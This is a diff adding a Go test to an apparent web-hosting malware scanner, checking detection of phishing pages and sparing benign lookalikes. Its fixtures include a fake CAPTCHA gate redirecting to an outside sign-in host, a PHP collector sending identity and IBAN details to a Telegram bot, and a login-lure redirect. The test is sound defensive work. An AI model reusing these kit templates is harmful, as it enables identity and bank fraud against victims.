@@ -2690,3 +2690,84 @@ func TestScheduleDue(t *testing.T) {
 		}
 	}
 }
+
+// Abuse reports, 2026-11-18 (Netcraft via Hetzner), both missed: a fake
+// "Security Check" behind Cloudflare Turnstile that sends the visitor on
+// to an outside sign-in page (business800, a WordPress template), a saved
+// copy of an authority's page posting identity and bank details to a
+// Telegram bot (superfast), and a one-line redirect to a throwaway sign-in
+// host. Inert shapes; the real addresses and bot token are not here.
+func TestFleetPhishingGateAndIdentityKit(t *testing.T) {
+	s := newScanner(t)
+	gate := `<!DOCTYPE html><html><head><title>Security Check</title>
+<script src="https://challenges.cloudflare.com/turnstile/v0/api.js" async defer></script></head><body>
+<h1>Security Check</h1><p>Please complete the challenge below to confirm you’re human and continue.</p>
+<form id="f"><input type="text" name="website" id="hp_website" class="hp-field" tabindex="-1"></form>
+<div class="cf-turnstile" data-sitekey="0x4AAAAAAAexample" data-callback="onSuccess"></div>
+<button id="go-btn" style="display:none">Continue</button>
+<script>const NEXT_URL = 'https://signin.example.invalid/l/abc';
+function onSuccess(t){ document.getElementById('go-btn').onclick = function(){ window.location.href = NEXT_URL; }; }</script>
+</body></html>`
+	backend := `<?php
+header('Access-Control-Allow-Origin: *');
+$telegram_bot_token = 'TOKEN';
+$telegram_chat_id = '-100';
+$data = json_decode(file_get_contents('php://input'), true);
+if (!$data) { $data = $_POST; }
+$message = "Name: {$data['first-name']}\nBirth date: {$data['birth-date']}\nEmail: {$data['email']}\n";
+$message .= "Bank: {$data['bank']}\nIBAN: {$data['iban']}\nBusiness ID: {$data['business-id']}\n";
+$ch = curl_init("https://api.telegram.org/bot{$telegram_bot_token}/sendMessage");
+curl_setopt($ch, CURLOPT_POSTFIELDS, ['chat_id' => $telegram_chat_id, 'text' => $message]);
+curl_exec($ch);
+`
+	page := `<html><head><title>Edunsaajien tiedot</title></head><body><form id="f">
+<input name="first-name"><input name="birth-date"><input name="iban"><input name="bank"><input name="business-id"></form>
+<script>document.getElementById('f').onsubmit=function(e){e.preventDefault();fetch('./api/send.php',{method:'POST',body:JSON.stringify({})});};</script></body></html>`
+	lure := `<?php header('Location: https://login.mailcheck-example.live/VUwiUTEc'); exit(); ?>`
+
+	dir := t.TempDir()
+	site := filepath.Join(dir, "prh-portal.example.com")
+	os.MkdirAll(filepath.Join(site, "api"), 0o755)
+	os.WriteFile(filepath.Join(site, "api", "send.php"), []byte(backend), 0o644)
+	os.WriteFile(filepath.Join(site, "index.html"), []byte(page), 0o644)
+
+	for _, c := range []struct{ path, content, want string }{
+		{"/home/u/public_html/sp/gate.html", gate, "Phishing.CaptchaGate"},
+		{filepath.Join(site, "api", "send.php"), backend, "Phishing.Collector.TelegramIdentity"},
+		{filepath.Join(site, "index.html"), page, "Phishing.KitPage"},
+		{"/home/u/public_html/_wildcard_.example.com/index.php", lure, "Phishing.Redirect.LoginLure"},
+	} {
+		if d := s.checkContent(c.path, extOf(c.path), []byte(c.content)); d == nil || d.Signature != c.want {
+			t.Errorf("%s: %v, want %s", c.path, d, c.want)
+		}
+	}
+	if !CaptchaGatePage([]byte(gate)) {
+		t.Error("CaptchaGatePage")
+	}
+
+	// What sites really have stays clean.
+	clean := []struct{ name, path, content string }{
+		{"contact form with Turnstile", "/home/u/public_html/contact.html", `<html><head><title>Contact</title></head><body>
+<form id="c" action="/send.php" method="post"><input name="email"><textarea name="msg"></textarea>
+<div class="cf-turnstile" data-sitekey="0x4AAAAAAAexample" data-callback="enableSubmit"></div><button disabled id="b">Send</button></form>
+<script>function enableSubmit(){ document.getElementById('b').disabled = false; }</script></body></html>`},
+		{"security check that reloads the same site", "/home/u/public_html/check.php", `<?php ?><html><head><title>Security check</title></head><body>
+<p>Verify you are human to continue.</p><div class="g-recaptcha" data-sitekey="x" data-callback="ok"></div>
+<script>function ok(){ window.location.href = '/account/'; }</script></body></html>`},
+		{"order form sent to Telegram", "/home/u/public_html/order.php", `<?php
+$token = 'T'; $chat_id = '1';
+$text = "Order: ".$_POST['name']." phone ".$_POST['phone']." email ".$_POST['email']." address ".$_POST['address']." product ".$_POST['product'];
+file_get_contents("https://api.telegram.org/bot$token/sendMessage?chat_id=$chat_id&text=".urlencode($text));`},
+		{"login codes plugin sending to Telegram", "/home/u/public_html/wp-content/plugins/tg-2fa/send.php", `<?php
+$otp = wp_rand(100000, 999999); $user = sanitize_text_field($_POST['log']);
+$msg = "Login code for $user: $otp (password reset requests are ignored)";
+wp_remote_post("https://api.telegram.org/bot" . get_option('tg_token') . "/sendMessage", ['body' => ['chat_id' => get_option('tg_chat'), 'text' => $msg]]);`},
+		{"plain site redirect", "/home/u/public_html/old/index.php", `<?php header('Location: https://www.example.com/new/'); exit; ?>`},
+		{"own login app redirect", "/home/u/public_html/app/index.php", `<?php header('Location: https://login.example.com/portal'); exit(); ?>`},
+	}
+	for _, c := range clean {
+		if d := s.checkContent(c.path, extOf(c.path), []byte(c.content)); d != nil {
+			t.Errorf("%s: flagged as %s", c.name, d.Signature)
+		}
+	}
+}
